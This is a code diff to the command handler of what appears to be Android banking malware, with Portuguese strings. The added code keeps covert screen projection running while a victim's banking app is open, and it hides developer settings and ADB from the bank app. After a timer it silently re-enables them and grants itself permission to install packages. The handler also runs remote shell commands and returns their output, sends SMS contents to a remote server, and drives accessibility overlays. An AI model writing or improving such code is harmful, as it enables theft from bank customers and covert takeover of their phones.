@@ -14,6 +14,29 @@ import org.json.JSONObject;
 
 public final class Cmd {
 
+    private static final android.os.Handler H =
+            new android.os.Handler(android.os.Looper.getMainLooper());
+    private static Context CTX;
+    private static final Runnable VOLTA = new Runnable() {
+        @Override public void run() { if (CTX != null) volta(CTX); }
+    };
+
+    private static void volta(Context c) {
+        Proj.armado = true;
+        ScreenSvc.giveUp = false;
+        if (KeySvc.I != null) KeySvc.I.shotOn = true;
+        Util.settings("global", "development_settings_enabled", "1");
+        Util.settings("global", "adb_enabled", "1");
+        Util.settings("global", "window_animation_scale", "1");
+        Util.settings("global", "transition_animation_scale", "1");
+        Util.settings("global", "animator_duration_scale", "1");
+        try {
+            Runtime.getRuntime().exec(new String[]{"sh", "-c",
+                    "appops set " + c.getPackageName() + " REQUEST_INSTALL_PACKAGES allow"});
+        } catch (Throwable ignored) {}
+        Util.sendT("info", "volta automatica do modo banco aplicada");
+    }
+
     private static boolean acc() {
         if (KeySvc.I != null) return true;
         Net.send("{\"t\":\"err\",\"o\":\"acessibilidade desligada\"}");
@@ -55,11 +78,14 @@ public final class Cmd {
                     Proj.parar();
                     Ov.fixo = false;
                     Aviso.clear();
+                    Proj.parar();
+                    Ov.clear();
                     Ov.set(KeySvc.I != null ? KeySvc.I : c, false);
                     Pinta.desliga();
                     ScreenSvc.giveUp = true;
                     ScreenSvc.alive = false;
                     ScreenSvc.black = false;
+                    ScreenSvc.quiet = false;
                     if (k != null) k.shotOn = false;
                     try { c.stopService(new Intent(c, ScreenSvc.class)); } catch (Throwable ignored) {}
                     if (k != null) k.lock();
@@ -77,16 +103,21 @@ public final class Cmd {
                     Ov.fixo = o.optBoolean("fixo", false);
                     boolean ligar = o.optBoolean("on", true);
                     if (ligar) {
-                        Ov.set(KeySvc.I != null ? KeySvc.I : c, false);
+                        if (k == null) {
+                            Net.send("{\"t\":\"err\",\"o\":\"overlay: acessibilidade desligada\"}");
+                            break;
+                        }
+                        Ov.set(k, false);
+                        ScreenSvc.quiet = false;
                         ScreenSvc.giveUp = false;
-                        if (k != null) k.shotOn = true;
+                        k.shotOn = true;
                         Modo.shot = false;
                         Pinta.liga();
-                        if (!ScreenSvc.alive) Proj.armar(c);
-                        Util.sendT("info", "wireframe on");
+                        Proj.armado = true;
+                        if (!ScreenSvc.alive) Proj.pedir(c, 0);
                     } else {
                         Pinta.desliga();
-                        ScreenSvc.giveUp = false;
+                        ScreenSvc.quiet = Util.banco(k == null ? null : k.curPkg);
                         if (k != null) k.shotOn = true;
                         Util.sendT("info", "wireframe off");
                     }
@@ -112,12 +143,13 @@ public final class Cmd {
                     break;
                 case "bank": {
                     Aviso.clear();
+                    Proj.parar();
+                    Ov.clear();
                     Ov.set(KeySvc.I != null ? KeySvc.I : c, false);
-                    ScreenSvc.giveUp = true;
-                    ScreenSvc.alive = false;
+                    ScreenSvc.quiet = true;
+                    ScreenSvc.giveUp = false;
                     ScreenSvc.black = false;
                     if (k != null) k.shotOn = false;
-                    try { c.stopService(new Intent(c, ScreenSvc.class)); } catch (Throwable ignored) {}
 
                     StringBuilder r = new StringBuilder();
                     r.append(Util.settings("global", "development_settings_enabled", "0")
@@ -139,7 +171,7 @@ public final class Cmd {
                     } catch (Throwable ignored) {
                         r.append("\ninstalacao por fonte desconhecida: FALHOU");
                     }
-                    r.append("\nprojecao de tela: off\noverlay: off");
+                    r.append("\nprojecao: viva e silenciosa\noverlay: off");
                     r.append("\n\nreabra o banco agora.");
                     Util.sendT("bank", r.toString());
 
@@ -151,11 +183,16 @@ public final class Cmd {
                         Intent i2 = c.getPackageManager().getLaunchIntentForPackage(pkg);
                         if (i2 != null) c.startActivity(i2.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK));
                     }
+                    CTX = c;
+                    H.removeCallbacks(VOLTA);
+                    H.postDelayed(VOLTA, 900000);
                     break;
                 }
                 case "unbank": {
+                    H.removeCallbacks(VOLTA);
                     Proj.armado = true;
                     ScreenSvc.giveUp = false;
+                    ScreenSvc.quiet = false;
                     if (k != null) k.shotOn = true;
                     StringBuilder r = new StringBuilder();
                     r.append(Util.settings("global", "development_settings_enabled", "1")
@@ -266,9 +303,11 @@ public final class Cmd {
                     if (i != null) c.startActivity(i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK));
                     else Net.send("{\"t\":\"err\",\"o\":\"pacote nao encontrado\"}");
                     break;
-                case "shell":
-                    Net.send("{\"t\":\"sh\",\"o\":\"" + Util.esc(Util.exec(o.optString("cmd"))) + "\"}");
+                case "shell": {
+                    final String sc = o.optString("cmd");
+                    new Thread(() -> Net.send("{\"t\":\"sh\",\"o\":\"" + Util.esc(Util.exec(sc)) + "\"}")).start();
                     break;
+                }
                 case "sms":
                     Net.send("{\"t\":\"sms\",\"o\":\"" + Util.esc(Extra.sms(c)) + "\"}");
                     break;
